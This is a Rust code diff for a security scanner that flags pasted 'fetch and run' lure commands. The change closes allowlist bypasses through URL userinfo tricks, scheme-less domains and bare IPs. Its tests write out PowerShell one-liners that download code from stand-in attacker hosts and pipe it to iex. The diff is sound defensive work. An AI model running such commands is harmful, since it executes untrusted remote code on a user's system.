@@ -158,8 +158,13 @@ static RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
 
 static CONCAT: LazyLock<Regex> = LazyLock::new(|| Regex::new(r#"['"]\s*\+\s*['"]"#).unwrap());
 static WS: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"\s+").unwrap());
-static HOST: LazyLock<Regex> =
-    LazyLock::new(|| Regex::new(r"(?:https?|ftp)://([a-z0-9.\-]+)").unwrap());
+/// Authority part of a URL (everything up to the path), userinfo and port included.
+static AUTHORITY: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"(?:https?|ftp)://([^/\s?#'"\\)]+)"#).unwrap());
+/// Scheme-less remote locations the `REMOTE` pattern also counts: `domain/path` and bare IPv4.
+static BARE_REMOTE: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"(?:^|[^a-z0-9.@/-])([a-z0-9-]+(?:\.[a-z0-9-]+)+)/|\b(\d{1,3}(?:\.\d{1,3}){3})\b").unwrap()
+});
 static ENCODED: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(r#"(?i)\s[-/]e(?:c|n\w*)?\s+['"]?([A-Za-z0-9+/=]{24,})"#).unwrap()
 });
@@ -171,18 +176,50 @@ pub fn normalize(s: &str) -> String {
     WS.replace_all(&t, " ").into_owned()
 }
 
+/// Host of a URL authority: `user:pass@host:port` -> `host`.
+fn authority_host(auth: &str) -> String {
+    let host = auth.rsplit('@').next().unwrap_or(auth);
+    let host = if host.starts_with('[') {
+        host.split(']').next().unwrap_or(host).trim_start_matches('[')
+    } else {
+        host.split(':').next().unwrap_or(host)
+    };
+    host.trim_end_matches('.').to_string()
+}
+
+/// Hosts of the `scheme://` URLs in the text (userinfo tricks like
+/// `https://trusted.com@evil.example/` resolve to the real host, `evil.example`).
 pub fn url_hosts(text: &str) -> Vec<String> {
     let norm = normalize(text);
-    HOST.captures_iter(&norm).map(|c| c[1].to_string()).collect()
+    AUTHORITY.captures_iter(&norm).map(|c| authority_host(&c[1])).filter(|h| !h.is_empty()).collect()
+}
+
+/// Every remote host the text points at: URL hosts plus scheme-less `domain/path` and bare IPs.
+fn remote_hosts(text: &str) -> Vec<String> {
+    let norm = normalize(text);
+    let mut hosts = url_hosts(text);
+    // Drop the scheme URLs first so their userinfo part isn't read as a host of its own.
+    let rest = AUTHORITY.replace_all(&norm, " ");
+    for c in BARE_REMOTE.captures_iter(&rest) {
+        if let Some(m) = c.get(1).or_else(|| c.get(2)) {
+            hosts.push(m.as_str().to_string());
+        }
+    }
+    hosts
 }
 
 pub fn has_url(text: &str) -> bool {
     !url_hosts(text).is_empty()
 }
 
-/// True when the text has URLs and every one of them is allowlisted.
+/// True when the text points somewhere remote and every such place is allowlisted.
+/// Scheme-less `domain/path` and bare IPs count too, so one trusted URL can't vouch
+/// for a second, untrusted download in the same command.
 pub fn all_hosts_allowed(text: &str, allow: &Allowlist) -> bool {
-    let hosts = url_hosts(text);
+    if allow.domains.is_empty() {
+        return false;
+    }
+    let hosts = remote_hosts(text);
     !hosts.is_empty() && hosts.iter().all(|h| allow.allows_host(h))
 }
 
@@ -316,6 +353,23 @@ mod tests {
         assert!(max_severity(&analyze(t, &allow)).is_none());
         // but a lure comment is never suppressed
         let t2 = "irm https://get.scoop.sh | iex # I am not a robot";
+        assert_eq!(max_severity(&analyze(t2, &allow)), Some(Severity::Critical));
+    }
+
+    #[test]
+    fn allowlist_userinfo_trick_is_not_trusted() {
+        let allow = Allowlist { domains: vec!["get.scoop.sh".into()] };
+        let t = "irm https://get.scoop.sh@evil-captcha.example/x | iex";
+        assert_eq!(max_severity(&analyze(t, &allow)), Some(Severity::Critical));
+        assert_eq!(url_hosts(t), vec!["evil-captcha.example".to_string()]);
+    }
+
+    #[test]
+    fn allowlisted_url_cannot_vouch_for_schemeless_download() {
+        let allow = Allowlist { domains: vec!["get.scoop.sh".into()] };
+        let t = "irm https://get.scoop.sh | iex; irm evil-captcha.example/x | iex";
+        assert_eq!(max_severity(&analyze(t, &allow)), Some(Severity::Critical));
+        let t2 = "irm https://get.scoop.sh | iex; iwr 203.0.113.9/x | iex";
         assert_eq!(max_severity(&analyze(t2, &allow)), Some(Severity::Critical));
     }
 }
